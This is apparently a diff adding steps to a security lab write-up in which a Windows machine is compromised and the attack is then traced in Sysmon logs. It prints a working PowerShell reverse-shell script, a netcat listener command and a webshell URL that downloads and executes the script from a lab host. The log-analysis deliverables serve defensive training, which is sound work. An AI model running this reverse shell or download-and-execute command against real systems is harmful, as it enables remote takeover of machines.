@@ -164,6 +164,103 @@ Thenreapply
 Sysmon64.exe -c sysmonconfig.xml
 ```
 
+**Step 2:**
+
+Download the ‘revshell.ps1’ provided to us. Include the following: 
+
+```
+# Create a TCP client to connect to the attacker's server
+$server = New-Object System.Net.Sockets.TcpClient('192.168.56.50', 8080)
+if ($server -eq $null) { exit 1 }
+
+# Get the network stream for communication
+$stream = $server.GetStream()
+$writer = New-Object System.IO.StreamWriter($stream)
+$buffer = New-Object Byte[] 1024
+$encoding = New-Object System.Text.AsciiEncoding
+
+do {
+    # Send the "PS> " prompt
+    $writer.Write($([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('UABTAD4AIAA='))))  # "PS> "
+    $writer.Flush()
+
+    # Wait for a command from the server
+    $read = $null
+    while ($stream.DataAvailable -or ($read = $stream.Read($buffer, 0, 1024)) -eq $null) { }
+
+    # Decode and execute the command
+    $data = $encoding.GetString($buffer, 0, $read)
+    $output = iex $data 2>&1 | Out-String
+
+    # Prepare response with current working directory
+    $prompt = $output + (Get-Location).Path + '> '
+    $sendBytes = $encoding.GetBytes($prompt)
+
+    # Send response back to server
+    $writer.Write($sendBytes, 0, $sendBytes.Length)
+    $writer.Flush()
+}
+while ($data -ne $([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('ZQB4AGkAdAA='))))  # "exit"
+
+# Close the stream and TCP connection
+$writer.Close()
+$server.Close()
+
+```
+
+**Step 3:** 
+
+Start the listener on attacking machine 
+
+```
+nc -lvnp 8080 
+```
+
+**Step 4:** 
+
+Retrieve our reverse shell - Using shell.aspx, retrieve revshell.ps1 by running the following command through our webshell: 
+
+```
+http://192.168.56.22/upload/shell.aspx?cmd=powershell.exe%20-exec%20Bypass%20-noexit%20-C%20%22IEX%20(New-Object%20Net.WebClient).DownloadString(%27http://192.168.56.50/revshell.ps1%27)%22
+```
+
+**Step 5:**
+
+Then you should be connected on victim machine: 
+
+![{03547DD6-7CAA-4D97-994A-01BBD3470175}](https://github.com/user-attachments/assets/44a64c2f-e50b-4421-ab94-6f12a8e42073)
+
+
+**Step 6:**
+
+Run some commands: 
+
+![{16E438C6-6091-48ED-9760-B941D18F761D}](https://github.com/user-attachments/assets/9ec88741-4f5c-45e7-a634-1395e725321a)
+
+![{AF230002-D401-4192-8176-88B4E8CFE252}](https://github.com/user-attachments/assets/d8741fa1-d2da-4203-87ce-4221835335fd)
+
+
+**Step 7:**
+
+Search sysmon logs and analyze to find out what happened and answer the following: 
+
+Deliverable #3.1: Which user initiated the PowerShell script?
+
+IIS APPPOOL\DefaultAppPool:
+
+![{6211E434-3F99-4FE7-AB6C-30761F6853B7}](https://github.com/user-attachments/assets/97b5e46e-45db-4b17-b884-53465edd8c83)
+
+Deliverable #3.2: Which process opened the network connection to port 8080?
+
+![{7FFB0093-D3E2-4208-B594-0A602036311F}](https://github.com/user-attachments/assets/ce9c115c-5a57-4015-b44f-de76f85b5798)
+
+Deliverable #3.3: Can you find the exact commands executed remotely (e.g., ipconfig)?
+
+![{FD91BAD7-E3D7-4C95-9F32-C5B1C5A053DF}](https://github.com/user-attachments/assets/d7c8fc9d-88c1-4bd6-868d-394992a5c310)
+
+It is not like it usually is where you can actually read the command line because it just shows the parent command line as the reverse shell:
+
+![{1817028F-4A40-4542-9D85-4CFE2C286BD6}](https://github.com/user-attachments/assets/4ae4620d-4f27-4af3-9dad-1f0ae8b0e836)
 
 
 
